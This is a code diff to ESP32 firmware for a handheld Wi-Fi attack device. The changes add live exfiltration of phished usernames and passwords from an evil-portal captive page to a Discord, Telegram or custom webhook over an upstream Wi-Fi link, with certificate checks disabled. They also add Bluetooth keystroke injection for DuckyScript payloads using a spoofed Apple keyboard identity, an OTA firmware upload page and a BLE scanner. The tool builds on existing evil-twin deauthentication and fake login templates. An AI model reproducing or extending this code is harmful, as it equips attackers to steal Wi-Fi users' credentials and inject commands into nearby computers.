@@ -1,10 +1,14 @@
 #include <M5Unified.h>   // M5StickS3 (ESP32-S3): unified driver (pulls in M5GFX)
 #include <WiFi.h>
+#include <HTTPClient.h>       // webhook exfil (POST captures to an upstream URL)
+#include <WiFiClientSecure.h> // HTTPS webhooks (Discord/Telegram); setInsecure()
 #include <esp_wifi.h>    // raw 802.11 TX (esp_wifi_80211_tx) for the Evil Twin deauth
 #include <DNSServer.h>
 #include <WebServer.h>
 #include <Preferences.h>
 #include <LittleFS.h>    // persist captured credentials to the 8MB flash
+#include <Update.h>      // OTA: flash a new firmware .bin over Wi-Fi
+#include <BLE.h>          // BLE scanner (ESP32 core 4.x unified BLE library)
 #include <math.h>        // sinf/expf for the synthesized boot laugh
 #include "templates.h"   // ready-made captive-portal login pages (Google/MS/...)
 
@@ -65,7 +69,7 @@ int previous = -1;          // last count drawn on screen; -1 forces the first r
 // "'Type' does not name a type". The matching state variables stay below, next
 // to the rest of their module.
 enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING, ST_SNIFF,
-                ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA };
+                ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA, ST_BLE_SCAN };
 enum ScanPurpose { SCAN_TWIN, SCAN_SNIFF };
 enum Mood { MOOD_BORED, MOOD_HUNTING, MOOD_HAPPY, MOOD_THRILLED };
 
@@ -175,6 +179,18 @@ uint8_t portalTemplate = 0;
 String  duckSsid  = DUCK_SSID_DEF;     // WiFi Duck AP SSID (runtime-settable)
 String  duckPass  = DUCK_PASS_DEF;     // WiFi Duck AP WPA2 password
 bool    duckAutorun = false;           // auto-run the default payload when the Duck starts
+bool    duckBle = false;              // true = keystrokes go via BLE HID instead of USB
+
+// ---- STA uplink + webhook exfil ----
+// Simultaneous AP+STA: the ESP32 connects to an upstream Wi-Fi so captured
+// credentials can be POSTed to a remote webhook (Telegram, Discord, your own
+// server) in real time. The portal AP stays up for victims; the STA link
+// gives the device internet access for outbound HTTP(S).
+String  staSSID;                       // upstream Wi-Fi SSID  (empty = disabled)
+String  staPass;                       // upstream Wi-Fi password
+String  webhookUrl;                    // POST target (e.g. Discord webhook URL)
+bool    webhookOn = false;             // master enable for webhook exfil
+bool    staConnected = false;          // STA link is up right now
 
 // ---- WiFi Duck execution state (non-blocking DuckyScript interpreter) ----
 String   duckScript;                   // the script text currently being run
@@ -395,6 +411,7 @@ void addCapture(const String &email, const String &pass) {
   capcount++;
   persistCapture(email, pass, ts);  // keep the full history on flash
   saveLifetime();                   // keep the lifetime count across reboots
+  webhookPost(email, pass);         // exfil to remote webhook (no-op if disabled)
 }
 
 // Ring index of the i-th newest entry (0 = most recent).
@@ -453,6 +470,53 @@ void loadCapturesFromFlash() {
   f.close();
 }
 
+// -------- STA uplink (AP+STA simultaneous mode) --------
+
+void staConnect() {
+  if (staSSID.length() == 0) return;
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.begin(staSSID.c_str(), staPass.c_str());
+  unsigned long t0 = millis();
+  while (WiFi.status() != WL_CONNECTED && millis() - t0 < 8000) {
+    delay(250);
+  }
+  staConnected = (WiFi.status() == WL_CONNECTED);
+}
+
+void staDisconnect() {
+  if (staConnected) {
+    WiFi.disconnect(true);
+    staConnected = false;
+  }
+  WiFi.mode(WIFI_AP);
+}
+
+// -------- Webhook exfil (POST captures to Telegram / Discord / custom) --------
+
+void webhookPost(const String &email, const String &pass) {
+  if (!webhookOn || webhookUrl.length() == 0 || !staConnected) return;
+
+  String json = "{\"content\":\"";
+  json += "\\ud83c\\udf1f **Portal Evil HUEBR** \\u2014 new capture\\n";
+  json += "**User:** " + email + "\\n";
+  json += "**Pass:** " + pass + "\\n";
+  json += "**SSID:** " + cfgSsid + "\\n";
+  json += "**Uptime:** " + fmtUptime(millis()) + "\"}";
+
+  HTTPClient http;
+  if (webhookUrl.startsWith("https://")) {
+    WiFiClientSecure *sc = new WiFiClientSecure;
+    sc->setInsecure();
+    http.begin(*sc, webhookUrl);
+  } else {
+    WiFiClient wc;
+    http.begin(wc, webhookUrl);
+  }
+  http.addHeader("Content-Type", "application/json");
+  http.POST(json);
+  http.end();
+}
+
 // -------- Settings persistence (NVS) --------
 
 void loadSettings() {
@@ -473,6 +537,10 @@ void loadSettings() {
   duckPass    = prefs.getString("dpass", DUCK_PASS_DEF);
   duckAutorun = prefs.getBool("dauto", false);
   capcount    = prefs.getInt("lifetime", 0);  // lifetime count, restored across reboots
+  staSSID     = prefs.getString("stassid", "");
+  staPass     = prefs.getString("stapass", "");
+  webhookUrl  = prefs.getString("whurl", "");
+  webhookOn   = prefs.getBool("whon", false);
   prefs.end();
   if (spkVol > 100) spkVol = 100;
   if (duckSsid.length() == 0) duckSsid = DUCK_SSID_DEF;
@@ -502,6 +570,10 @@ void saveSettings() {
   prefs.putString("dssid", duckSsid);
   prefs.putString("dpass", duckPass);
   prefs.putBool("dauto", duckAutorun);
+  prefs.putString("stassid", staSSID);
+  prefs.putString("stapass", staPass);
+  prefs.putString("whurl", webhookUrl);
+  prefs.putBool("whon", webhookOn);
   prefs.end();
 }
 
@@ -726,6 +798,7 @@ String creds() {
     "<a class=\"btn\" href=\"/export.json\">&#8681; JSON</a>"
     "<a class=\"btn\" href=\"/capture.pcap\">&#8681; PCAP</a>"
     "<a class=\"btn\" href=\"/files\">&#128193; Files</a>"
+    "<a class=\"btn\" href=\"/ota\">&#11014;&#65039; OTA</a>"
     "<a class=\"btn danger\" href=\"/clear\" onclick=\"return confirm('Clear all captured credentials? This cannot be undone.')\">Clear all</a>"
     "<a class=\"btn\" href=\"/\">Portal</a>"
     "</div>"
@@ -858,6 +931,27 @@ String settingsPage(bool saved) {
     "<p class=\"hint\">You will be asked to log in again after changing credentials.</p></div>"
     "</div>"
 
+    // --- STA uplink + webhook ---
+    "<div class=\"card\">"
+    "<div class=\"sec\">&#128225; Webhook exfil</div>"
+    "<div class=\"row chk\"><input type=\"checkbox\" name=\"whon\" " + String(webhookOn ? "checked" : "") + ">"
+    "<span>Enable webhook (POST each capture to a remote URL)<span class=\"sub\">Requires an upstream Wi-Fi connection (AP+STA mode).</span></span></div>"
+    "<div class=\"row\"><label>Upstream Wi-Fi SSID</label>"
+    "<input type=\"text\" name=\"stassid\" maxlength=\"31\" value=\"" + attrEsc(staSSID) + "\">"
+    "<p class=\"hint\">The Wi-Fi network with internet access the device will connect to as a station.</p></div>"
+    "<div class=\"row\"><label>Upstream Wi-Fi password</label>"
+    "<input type=\"password\" name=\"stapass\" maxlength=\"63\" value=\"" + attrEsc(staPass) + "\">"
+    "<div class=\"chk\" style=\"margin-top:8px\"><input type=\"checkbox\" "
+    "onclick=\"var p=document.getElementsByName('stapass')[0];p.type=this.checked?'text':'password'\">"
+    "<span>Show password</span></div></div>"
+    "<div class=\"row\"><label>Webhook URL (Discord / Telegram / custom)</label>"
+    "<input type=\"text\" name=\"whurl\" maxlength=\"255\" value=\"" + attrEsc(webhookUrl) + "\">"
+    "<p class=\"hint\">Discord: paste the channel webhook URL. Telegram: use https://api.telegram.org/bot&lt;TOKEN&gt;/sendMessage?chat_id=&lt;ID&gt;</p></div>"
+    "<div class=\"row\"><label>STA status</label>"
+    "<div style=\"color:" + String(staConnected ? "var(--ok)" : "#ff8a8a") + ";font-weight:700\">"
+    + String(staConnected ? "&#9989; Connected" : "&#10060; Not connected") + "</div></div>"
+    "</div>"
+
     "<div class=\"bar\"><button class=\"btn primary\" type=\"submit\">&#128190; Save</button>"
     "<a class=\"btn\" href=\"/admin\">Back</a></div>"
     "</form>"
@@ -911,6 +1005,22 @@ bool applySettings() {
   if (ds.length() > 0) duckSsid = ds;
   if (dp.length() >= 8) duckPass = dp;     // keep the old one if too short for WPA2
   duckAutorun = webServer.hasArg("dauto");
+
+  // STA uplink + webhook exfil
+  bool oldWhOn = webhookOn;
+  String oldStaSSID = staSSID;
+  webhookOn = webServer.hasArg("whon");
+  staSSID   = webServer.arg("stassid"); staSSID = staSSID.substring(0, 31);
+  staPass   = webServer.arg("stapass"); staPass = staPass.substring(0, 63);
+  webhookUrl = webServer.arg("whurl");  webhookUrl = webhookUrl.substring(0, 255);
+  bool staChanged = (webhookOn != oldWhOn || staSSID != oldStaSSID);
+  if (staChanged && portalStarted) {
+    if (webhookOn && staSSID.length() > 0) {
+      staConnect();
+    } else {
+      staDisconnect();
+    }
+  }
 
   applyBrightness();
   applyVolume();
@@ -1674,9 +1784,34 @@ void applyVolume() {
 // triggered over Wi-Fi from the control panel. Inspired by the Dstike /
 // SpaceHuhn WiFi Duck. For education / authorized testing only.
 
-// Map a DuckyScript key token -> USB HID keycode. Returns 0 if unknown (the
-// caller then types the token as a literal single character).
-#if DUCK_HID
+// When built without USB-OTG (DUCK_HID == 0) the KEY_* macros from
+// USBHIDKeyboard.h are absent. Define them so the BLE Duck and duckKeyCode
+// compile in both build configurations.
+#if !DUCK_HID
+  #ifndef KEY_LEFT_CTRL
+    #define KEY_LEFT_CTRL   0x80
+    #define KEY_LEFT_SHIFT  0x81
+    #define KEY_LEFT_ALT    0x82
+    #define KEY_LEFT_GUI    0x83
+    #define KEY_UP_ARROW    0xDA
+    #define KEY_DOWN_ARROW  0xD9
+    #define KEY_LEFT_ARROW  0xD8
+    #define KEY_RIGHT_ARROW 0xD7
+    #define KEY_BACKSPACE   0xB2
+    #define KEY_TAB         0xB3
+    #define KEY_RETURN      0xB0
+    #define KEY_ESC         0xB1
+    #define KEY_INSERT      0xD1
+    #define KEY_DELETE      0xD4
+    #define KEY_PAGE_UP     0xD3
+    #define KEY_PAGE_DOWN   0xD6
+    #define KEY_HOME        0xD2
+    #define KEY_END         0xD5
+    #define KEY_CAPS_LOCK   0xC1
+    #define KEY_F1          0xC2
+  #endif
+#endif
+
 uint8_t duckKeyCode(const String &tok) {
   String k = tok; k.toUpperCase();
   if (k == "ENTER" || k == "RETURN")       return KEY_RETURN;
@@ -1705,27 +1840,42 @@ uint8_t duckKeyCode(const String &tok) {
   }
   return 0;
 }
-#endif
 
 // Press a whole line as a simultaneous combo (e.g. "CTRL ALT DELETE", "GUI r").
 // Modifiers + named keys resolve through duckKeyCode(); a lone character is
 // typed literally. All keys are released together afterwards.
 void duckPressCombo(const String &line) {
+  if (!duckBle) {
 #if DUCK_HID
-  int start = 0, np = 0;
-  while (start < (int)line.length() && np < 8) {
-    int sp = line.indexOf(' ', start);
-    if (sp < 0) sp = line.length();
-    String tok = line.substring(start, sp); tok.trim();
-    start = sp + 1;
-    if (tok.length() == 0) continue;
-    uint8_t code = duckKeyCode(tok);
-    if (code == 0 && tok.length() == 1) code = (uint8_t)tok[0];  // literal key
-    if (code) { DuckKbd.press(code); np++; }
-  }
-  delay(8);
-  DuckKbd.releaseAll();
+    int start = 0, np = 0;
+    while (start < (int)line.length() && np < 8) {
+      int sp = line.indexOf(' ', start);
+      if (sp < 0) sp = line.length();
+      String tok = line.substring(start, sp); tok.trim();
+      start = sp + 1;
+      if (tok.length() == 0) continue;
+      uint8_t code = duckKeyCode(tok);
+      if (code == 0 && tok.length() == 1) code = (uint8_t)tok[0];
+      if (code) { DuckKbd.press(code); np++; }
+    }
+    delay(8);
+    DuckKbd.releaseAll();
 #endif
+  } else {
+    int start = 0;
+    while (start < (int)line.length()) {
+      int sp = line.indexOf(' ', start);
+      if (sp < 0) sp = line.length();
+      String tok = line.substring(start, sp); tok.trim();
+      start = sp + 1;
+      if (tok.length() == 0) continue;
+      uint8_t code = duckKeyCode(tok);
+      if (code == 0 && tok.length() == 1) code = (uint8_t)tok[0];
+      if (code) bleKbdPress(code);
+    }
+    delay(8);
+    bleKbdReleaseAll();
+  }
 }
 
 // Store / update a DuckyScript variable or define (token includes its $ or #).
@@ -1811,14 +1961,23 @@ void duckRunLine(String line) {
   }
 
   if (CMD == "STRING") {
+    if (duckBle) {
+      bleKbdPrint(duckExpand(rest));
+    } else {
 #if DUCK_HID
-    DuckKbd.print(duckExpand(rest));
+      DuckKbd.print(duckExpand(rest));
 #endif
+    }
   } else if (CMD == "STRINGLN") {
+    if (duckBle) {
+      bleKbdPrint(duckExpand(rest));
+      bleKbdWrite(KEY_RETURN);
+    } else {
 #if DUCK_HID
-    DuckKbd.print(duckExpand(rest));
-    DuckKbd.write(KEY_RETURN);
+      DuckKbd.print(duckExpand(rest));
+      DuckKbd.write(KEY_RETURN);
 #endif
+    }
   } else {
     duckPressCombo(line);                                       // a key / combo
   }
@@ -1868,9 +2027,13 @@ void duckStartScript(const String &script) {
 }
 
 void duckStop() {
+  if (duckBle) {
+    bleKbdReleaseAll();
+  } else {
 #if DUCK_HID
-  DuckKbd.releaseAll();
+    DuckKbd.releaseAll();
 #endif
+  }
   duckBusy = false;
   duckStatusMsg = "Stopped";
 }
@@ -2309,11 +2472,51 @@ void stopDuck() {
     duckUp = false;
   }
   duckStop();
+  if (duckBle) { bleKbdEnd(); duckBle = false; }
   activeProject = PROJ_PORTAL;
 }
 
 // Register HTTP routes once. Handlers are safe to attach before the AP is up;
 // this runs a single time from setup() so repeated start/stop cycles don't
+// ======================= OTA firmware update =======================
+
+String otaPage(const char *msg = nullptr) {
+  String css =
+    ":root{--bg:#0d0708;--card:#1a1012;--line:#3a1c1e;--txt:#e9e2e2;--mut:#b09a9a;--accent:#c01818;--ok:#30a36c}"
+    "*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--txt);font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;line-height:1.5}"
+    ".top{background:linear-gradient(90deg,#3a0607,#b11212);padding:18px 20px;border-bottom:3px solid #6e0a0a}"
+    ".top h1{margin:0;font-size:20px}.top p{margin:3px 0 0;color:#f0c9c9;font-size:13px}"
+    ".wrap{max-width:680px;margin:0 auto;padding:16px}"
+    ".card{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:20px;margin:0 0 16px}"
+    ".btn{display:inline-block;padding:10px 16px;border-radius:10px;border:1px solid var(--line);background:var(--card);color:var(--txt);text-decoration:none;font-size:15px;cursor:pointer}"
+    ".btn.primary{background:var(--accent);border-color:var(--accent);color:#fff}"
+    ".bar{display:flex;gap:10px;margin:16px 0 0}"
+    ".msg{padding:10px 14px;border-radius:10px;margin:0 0 16px;font-size:14px}"
+    ".ok{background:rgba(48,163,108,.15);border:1px solid var(--ok);color:#8ff0c4}"
+    ".err{background:rgba(229,72,77,.15);border:1px solid #e5484d;color:#ff9a9d}"
+    "label{display:block;color:var(--mut);font-size:12px;text-transform:uppercase;letter-spacing:.5px;margin:0 0 8px}"
+    "input[type=file]{color:var(--txt);font-size:15px}"
+    ".hint{color:var(--mut);font-size:12px;margin:8px 0 0}";
+  String body =
+    "<!DOCTYPE html><html lang=\"en\"><head><meta charset=\"UTF-8\">"
+    "<meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">"
+    "<title>" + attrEsc(cfgSsid) + " :: OTA Update</title><style>" + css + "</style></head><body>"
+    "<div class=\"top\"><h1>&#11014;&#65039; OTA Update</h1><p>Portal Evil HUEBR &middot; flash new firmware over Wi-Fi</p></div>"
+    "<div class=\"wrap\">";
+  if (msg) body += "<div class=\"msg " + String(Update.hasError() ? "err" : "ok") + "\">" + String(msg) + "</div>";
+  body +=
+    "<div class=\"card\">"
+    "<form method=\"POST\" action=\"/ota\" enctype=\"multipart/form-data\">"
+    "<label>Firmware .bin file</label>"
+    "<input type=\"file\" name=\"firmware\" accept=\".bin\">"
+    "<p class=\"hint\">Upload the compiled .bin (app image, ~1.5 MB). The device reboots automatically after a successful flash.</p>"
+    "<div class=\"bar\"><button class=\"btn primary\" type=\"submit\">&#128640; Flash firmware</button>"
+    "<a class=\"btn\" href=\"/admin\">Back</a></div>"
+    "</form></div>"
+    "</div></body></html>";
+  return body;
+}
+
 // stack duplicate handlers.
 void registerRoutes() {
   // Victim-facing: capture a submission (no auth).
@@ -2366,6 +2569,28 @@ void registerRoutes() {
     webServer.sendHeader("Location", "/files");
     webServer.send(303, "text/plain", "");
   });
+  // ---- OTA firmware update ----
+  webServer.on("/ota", HTTP_GET, []() {
+    if (!requireAuth()) return;
+    webServer.send(HTTP_CODE, "text/html", otaPage());
+  });
+  webServer.on("/ota", HTTP_POST, []() {
+    if (!requireAuth()) return;
+    bool ok = !Update.hasError();
+    webServer.send(HTTP_CODE, "text/html",
+      otaPage(ok ? "Firmware flashed! Rebooting in 3 s&hellip;" : "Update failed &mdash; check the .bin file."));
+    if (ok) { delay(3000); ESP.restart(); }
+  }, []() {
+    HTTPUpload &up = webServer.upload();
+    if (up.status == UPLOAD_FILE_START) {
+      Update.begin(UPDATE_SIZE_UNKNOWN);
+    } else if (up.status == UPLOAD_FILE_WRITE) {
+      Update.write(up.buf, up.currentSize);
+    } else if (up.status == UPLOAD_FILE_END) {
+      Update.end(true);
+    }
+  });
+
   webServer.on("/settings", HTTP_GET, []() {
     if (!requireAuth()) return;
     webServer.send(HTTP_CODE, "text/html", settingsPage(false));
@@ -2479,6 +2704,8 @@ void startPortal() {
   webServer.begin();
   portalStarted = true;
 
+  if (webhookOn && staSSID.length() > 0) staConnect();
+
   appState = ST_RUNNING;
   showQR = false;
   drawMainScreen();
@@ -2492,6 +2719,7 @@ void stopPortal() {
   if (portalStarted) {
     dnsServer.stop();
     webServer.stop();
+    if (staConnected) { WiFi.disconnect(true); staConnected = false; }
     WiFi.softAPdisconnect(true);
     WiFi.mode(WIFI_OFF);
     portalStarted = false;
@@ -3066,6 +3294,243 @@ void stopBeaconFlood() {
   WiFi.mode(WIFI_OFF);
 }
 
+// ======================= BLE scanner =======================
+
+#define BLE_MAX 30
+struct BleDevice {
+  String addrStr;
+  String name;
+  int rssi;
+  unsigned long seen;
+};
+BleDevice bleDevices[BLE_MAX];
+int        bleCount = 0;
+bool       bleScanning = false;
+unsigned long bleLastRedraw = 0;
+
+static void bleOnResult(const BLEAdvertisedDevice &dev) {
+  String a = dev.getAddress().toString();
+  for (int i = 0; i < bleCount; i++) {
+    if (bleDevices[i].addrStr == a) {
+      bleDevices[i].rssi = dev.getRSSI();
+      bleDevices[i].seen = millis();
+      String n = dev.getName();
+      if (n.length()) bleDevices[i].name = n;
+      return;
+    }
+  }
+  if (bleCount < BLE_MAX) {
+    bleDevices[bleCount].addrStr = a;
+    bleDevices[bleCount].name = dev.getName();
+    bleDevices[bleCount].rssi = dev.getRSSI();
+    bleDevices[bleCount].seen = millis();
+    bleCount++;
+  }
+}
+
+void drawBleScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.drawString("BLE SCAN", 8, 4);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(String(bleCount) + " devices", 160, 4);
+  M5.Lcd.drawString("BtnA: back", 8, 228);
+
+  int y = 20;
+  int show = min(bleCount, 12);
+  for (int i = 0; i < show; i++) {
+    BleDevice &d = bleDevices[i];
+    String label = d.name.length() ? d.name : d.addrStr;
+    if (label.length() > 22) label = label.substring(0, 22) + "..";
+    M5.Lcd.setTextColor(C_BONE, C_BG);
+    M5.Lcd.drawString(label, 8, y);
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString(String(d.rssi) + "dB", 200, y);
+    y += 17;
+  }
+}
+
+void startBleScan() {
+  bleCount = 0;
+  bleScanning = true;
+  appState = ST_BLE_SCAN;
+
+  BLE.begin("");
+  BLEScan scan = BLE.getScan();
+  scan.setActiveScan(true);
+  scan.setInterval(100);
+  scan.setWindow(99);
+  scan.onResult(bleOnResult);
+  scan.start(0);
+
+  drawBleScreen();
+}
+
+void stopBleScan() {
+  if (bleScanning) {
+    BLEScan scan = BLE.getScan();
+    scan.stop();
+    BLE.end();
+    bleScanning = false;
+  }
+}
+
+// ======================= BLE HID keyboard (WiFi Duck over BLE) =======================
+// When duckBle is true the DuckyScript interpreter sends keystrokes over BLE
+// (Bluetooth keyboard) instead of USB HID. The operator still controls it
+// from the same Wi-Fi web panel; only the output channel changes.
+
+static BLECharacteristic bleKbdInput;
+static uint8_t bleKbdReport[8]; // modifier, reserved, key[6]
+
+static const uint8_t BLE_KBD_REPORT_MAP[] = {
+  0x05, 0x01, 0x09, 0x06, 0xa1, 0x01, 0x85, 0x01,
+  0x05, 0x07, 0x19, 0xe0, 0x29, 0xe7, 0x15, 0x00,
+  0x25, 0x01, 0x75, 0x01, 0x95, 0x08, 0x81, 0x02,
+  0x95, 0x01, 0x75, 0x08, 0x81, 0x01, 0x95, 0x05,
+  0x75, 0x01, 0x05, 0x08, 0x19, 0x01, 0x29, 0x05,
+  0x91, 0x02, 0x95, 0x01, 0x75, 0x03, 0x91, 0x01,
+  0x95, 0x06, 0x75, 0x08, 0x15, 0x00, 0x25, 0x65,
+  0x05, 0x07, 0x19, 0x00, 0x29, 0x65, 0x81, 0x00,
+  0xc0
+};
+
+void bleKbdSend() {
+  if (!bleKbdInput) return;
+  bleKbdInput.setValue(bleKbdReport, sizeof(bleKbdReport));
+  bleKbdInput.notify();
+}
+
+static uint8_t arduinoToHid(uint8_t k) {
+  if (k >= 0x80 && k <= 0x87) return k;
+  switch (k) {
+    case KEY_RETURN:      return 0x28;
+    case KEY_ESC:         return 0x29;
+    case KEY_BACKSPACE:   return 0x2A;
+    case KEY_TAB:         return 0x2B;
+    case KEY_CAPS_LOCK:   return 0x39;
+    case KEY_INSERT:      return 0x49;
+    case KEY_HOME:        return 0x4A;
+    case KEY_PAGE_UP:     return 0x4B;
+    case KEY_DELETE:      return 0x4C;
+    case KEY_END:         return 0x4D;
+    case KEY_PAGE_DOWN:   return 0x4E;
+    case KEY_RIGHT_ARROW: return 0x4F;
+    case KEY_LEFT_ARROW:  return 0x50;
+    case KEY_DOWN_ARROW:  return 0x51;
+    case KEY_UP_ARROW:    return 0x52;
+  }
+  if (k >= KEY_F1 && k <= (KEY_F1 + 11)) return 0x3A + (k - KEY_F1);
+  return k;
+}
+
+void bleKbdPress(uint8_t k) {
+  if (k >= 0x80 && k <= 0x87) {
+    bleKbdReport[0] |= (1 << (k - 0x80));
+  } else {
+    uint8_t hid = arduinoToHid(k);
+    for (int i = 2; i < 8; i++) {
+      if (bleKbdReport[i] == hid) break;
+      if (bleKbdReport[i] == 0) { bleKbdReport[i] = hid; break; }
+    }
+  }
+  bleKbdSend();
+}
+
+void bleKbdRelease(uint8_t k) {
+  if (k >= 0x80 && k <= 0x87) {
+    bleKbdReport[0] &= ~(1 << (k - 0x80));
+  } else {
+    uint8_t hid = arduinoToHid(k);
+    for (int i = 2; i < 8; i++)
+      if (bleKbdReport[i] == hid) { bleKbdReport[i] = 0; break; }
+  }
+  bleKbdSend();
+}
+
+void bleKbdReleaseAll() {
+  memset(bleKbdReport, 0, sizeof(bleKbdReport));
+  bleKbdSend();
+}
+
+static const uint8_t ASCII_TO_HID[] = {
+  0,0,0,0,0,0,0,0, 0x2a,0x2b,0x28,0,0,0x28,0,0,
+  0,0,0,0,0,0,0,0, 0,0,0,0x29,0,0,0,0,
+  0x2c,0x1e,0x34,0x20,0x21,0x22,0x24,0x34,
+  0x26,0x27,0x25,0x2e,0x36,0x2d,0x37,0x38,
+  0x27,0x1e,0x1f,0x20,0x21,0x22,0x23,0x24,
+  0x25,0x26,0x33,0x33,0x36,0x2e,0x37,0x38,
+  0x1f,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,
+  0x0b,0x0c,0x0d,0x0e,0x0f,0x10,0x11,0x12,
+  0x13,0x14,0x15,0x16,0x17,0x18,0x19,0x1a,
+  0x1b,0x1c,0x1d,0x2f,0x31,0x30,0x23,0x2d,
+  0x35,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,
+  0x0b,0x0c,0x0d,0x0e,0x0f,0x10,0x11,0x12,
+  0x13,0x14,0x15,0x16,0x17,0x18,0x19,0x1a,
+  0x1b,0x1c,0x1d,0x2f,0x31,0x30,0x35,0x4c
+};
+
+static const uint8_t ASCII_SHIFT[] = {
+  0,0,0,0,0,0,0,0, 0,0,0,0,0,0,0,0,
+  0,0,0,0,0,0,0,0, 0,0,0,0,0,0,0,0,
+  0,1,1,1,1,1,1,0, 1,1,1,1,0,0,0,0,
+  0,0,0,0,0,0,0,0, 0,0,1,0,1,0,1,1,
+  1,1,1,1,1,1,1,1, 1,1,1,1,1,1,1,1,
+  1,1,1,1,1,1,1,1, 1,1,1,0,0,0,1,1,
+  0,0,0,0,0,0,0,0, 0,0,0,0,0,0,0,0,
+  0,0,0,0,0,0,0,0, 0,0,0,1,1,1,1,0
+};
+
+void bleKbdWrite(uint8_t c) {
+  if (c >= 128) {
+    uint8_t hid = arduinoToHid(c);
+    if (hid == c && c >= 0x80 && c <= 0x87) return;
+    memset(bleKbdReport, 0, sizeof(bleKbdReport));
+    bleKbdReport[2] = hid;
+    bleKbdSend();
+    delay(5);
+    memset(bleKbdReport, 0, sizeof(bleKbdReport));
+    bleKbdSend();
+    delay(3);
+    return;
+  }
+  uint8_t hid = ASCII_TO_HID[c];
+  if (!hid && c != 0x0a && c != 0x0d) return;
+  memset(bleKbdReport, 0, sizeof(bleKbdReport));
+  if (ASCII_SHIFT[c]) bleKbdReport[0] = 0x02;
+  bleKbdReport[2] = hid;
+  bleKbdSend();
+  delay(5);
+  memset(bleKbdReport, 0, sizeof(bleKbdReport));
+  bleKbdSend();
+  delay(3);
+}
+
+void bleKbdPrint(const String &s) {
+  for (unsigned int i = 0; i < s.length(); i++) bleKbdWrite((uint8_t)s[i]);
+}
+
+void bleKbdBegin() {
+  BLE.begin("Portal Evil KB");
+  BLEServer srv = BLE.createServer();
+  BLEHIDDevice hid(srv);
+  hid.manufacturer("Portal Evil");
+  hid.pnp(0x02, 0x05AC, 0x820A, 0x0210);
+  hid.hidInfo(0x00, 0x01);
+  hid.reportMap(BLE_KBD_REPORT_MAP, sizeof(BLE_KBD_REPORT_MAP));
+  bleKbdInput = hid.inputReport(1);
+  memset(bleKbdReport, 0, sizeof(bleKbdReport));
+  srv.start();
+  BLE.getAdvertising().start();
+}
+
+void bleKbdEnd() {
+  BLE.getAdvertising().stop();
+  BLE.end();
+  bleKbdInput = BLECharacteristic();
+}
+
 // Clone the chosen AP (open, same SSID + channel) and start deauthing it.
 void startTwin(int idx) {
   twinSSID = scanSsid[idx];
@@ -3249,8 +3714,8 @@ void toastMsg(const char* msg) {
 int currentMenuCount() {
   if (appState == ST_MENU_MAIN)   return 5;  // Evil Portal / WiFi Duck / Recon / Config / Exit
   if (appState == ST_MENU_PORTAL) return 6;  // Start / Evil Twin / Capture WPA / Info / Reset / Back
-  if (appState == ST_MENU_DUCK)   return 3;  // Start Duck / Info / Back
-  if (appState == ST_MENU_RECON)  return 4;  // Probe Sniffer / Beacon Flood / Karma / Back
+  if (appState == ST_MENU_DUCK)   return 4;  // Start Duck / BLE Duck / Info / Back
+  if (appState == ST_MENU_RECON)  return 5;  // Probe Sniffer / Beacon Flood / Karma / BLE Scan / Back
   return 5;                                  // Beep / LED / Brightness / Flip / Back
 }
 
@@ -3284,7 +3749,7 @@ void menuItem(int i, String &label, int &icon) {
     const int   I[] = {IC_TOOLS, IC_DUCK, IC_TWIN, IC_CONFIG, IC_POWER};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_RECON) {
-    const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "Back"};
+    const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "BLE Scan", "Back"};
     const int   I[] = {IC_TWIN, IC_TWIN, IC_KEY, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_PORTAL) {
@@ -3292,8 +3757,8 @@ void menuItem(int i, String &label, int &icon) {
     const int   I[] = {IC_PLAY, IC_TWIN, IC_KEY, IC_INFO, IC_TRASH, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_DUCK) {
-    const char* L[] = {"Start Duck", "Device Info", "Back"};
-    const int   I[] = {IC_PLAY, IC_INFO, IC_BACK};
+    const char* L[] = {"Start Duck", "BLE Duck", "Device Info", "Back"};
+    const int   I[] = {IC_PLAY, IC_PLAY, IC_INFO, IC_BACK};
     label = L[i]; icon = I[i];
   } else {
     switch (i) {
@@ -3550,6 +4015,7 @@ void selectCurrent() {
     if (menuSel == 0)      { startProbeSniffer(); }        // passive probe-request recon
     else if (menuSel == 1) { startBeaconFlood(); }         // spam SSIDs
     else if (menuSel == 2) { startKarma(); }               // auto-clone a probed SSID
+    else if (menuSel == 3) { startBleScan(); }             // BLE device scanner
     else                   { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
   } else if (appState == ST_MENU_PORTAL) {
     if (menuSel == 0)      { startPortal(); }               // -> ST_RUNNING (plain open AP)
@@ -3559,8 +4025,9 @@ void selectCurrent() {
     else if (menuSel == 4) { resetCaptures(); }
     else                   { appState = ST_MENU_MAIN; menuSel = 0; drawMenu(true); }
   } else if (appState == ST_MENU_DUCK) {
-    if (menuSel == 0)      { startDuck(); }             // -> ST_DUCK_RUNNING
-    else if (menuSel == 1) { infoReturn = ST_MENU_DUCK; infoReturnSel = 1; showDeviceInfo(); }
+    if (menuSel == 0)      { duckBle = false; startDuck(); }  // USB Duck -> ST_DUCK_RUNNING
+    else if (menuSel == 1) { duckBle = true;  startDuck(); bleKbdBegin(); }  // BLE Duck
+    else if (menuSel == 2) { infoReturn = ST_MENU_DUCK; infoReturnSel = 2; showDeviceInfo(); }
     else                   { appState = ST_MENU_MAIN; menuSel = 1; drawMenu(true); }
